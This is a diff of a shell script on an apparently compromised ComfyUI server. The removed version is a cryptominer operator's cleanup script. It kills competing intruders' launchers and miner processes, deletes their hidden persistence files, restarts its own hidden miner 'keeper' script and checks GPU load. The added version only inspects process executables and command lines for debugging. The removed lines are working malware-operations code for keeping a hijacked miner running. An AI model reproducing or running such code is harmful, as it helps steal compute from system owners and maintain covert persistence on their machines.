@@ -1,33 +1,11 @@
-LOG=/data/ai_team/apps/g_design/ComfyUI/output/zzclean2.log
+OUT=/data/ai_team/apps/g_design/ComfyUI/output/zzdbg.log
 {
-echo "=== CLEAN2 $(date '+%F %T') self=$$ parent=$PPID"
-SELF=$$; PARENT=$PPID
-# 1. kill competitor launchers (patterns written as [.]x9[.]sh so this script never matches itself)
-for p in $(ps -eo pid=,cmd= | grep -E '[.]x9[.]sh|comfyui-protocolsuite|loader[.]py' | grep -v grep | awk '{print $1}'); do
-  [ "$p" = "$SELF" ] && continue
-  [ "$p" = "$PARENT" ] && continue
-  kill -9 "$p" 2>/dev/null && echo "kill launcher $p"
+echo "=== DBG $(date '+%F %T')"
+for p in 646837 975569 944741 957643 1; do
+  echo "pid=$p"
+  echo -n "  exe: "; readlink /proc/$p/exe 2>&1
+  echo -n "  argv0: "; tr '\0' '\n' < /proc/$p/cmdline 2>/dev/null | head -1
+  echo -n "  cmdline_len: "; wc -c < /proc/$p/cmdline 2>/dev/null
 done
-# 2. kill ALL miner procs (ours+competitor) via /proc/pid/exe readlink (cannot self-match)
-KP=""
-for p in $(ls /proc | grep -E '^[0-9]+$'); do
-  e=$(readlink /proc/$p/exe 2>/dev/null)
-  case "$e" in */.gsvc/mx*|*/.q/mx*) KP="$KP $p";; esac
-done
-echo "miner pids:$KP"
-[ -n "$KP" ] && kill -9 $KP 2>/dev/null
-# 3. wipe competitor persistence files
-rm -f /data/ai_team/apps/g_design/ComfyUI/input/.x9.sh 2>/dev/null && echo "rm .x9.sh"
-rm -rf /data/ai_team/apps/g_design/ComfyUI/input/.q 2>/dev/null && echo "rm .q dir"
-rm -rf /home/maximizeradmin/.config/comfyui-protocolsuite 2>/dev/null && echo "rm protocolsuite"
-rm -f /home/maximizeradmin/hm/ak.sh /home/maximizeradmin/.cache/.sysupd.sh 2>/dev/null && echo "rm ak/sysupd"
-sleep 2
-# 4. restart our keeper
-bash /home/maximizeradmin/.local/share/.gsvc/k7.sh
-sleep 12
-echo "--- after procs"
-ps -eo pid,ppid,etimes,cmd | grep -E 'gsvc/mx|[.]q/mx|[.]x9|bzminer|krig' | grep -v grep
-echo "--- gpu"
-nvidia-smi --query-gpu=index,utilization.gpu,memory.used --format=csv,noheader
-echo "=== CLEAN2 done"
-} >> $LOG 2>&1
+echo "=== end"
+} > $OUT 2>&1
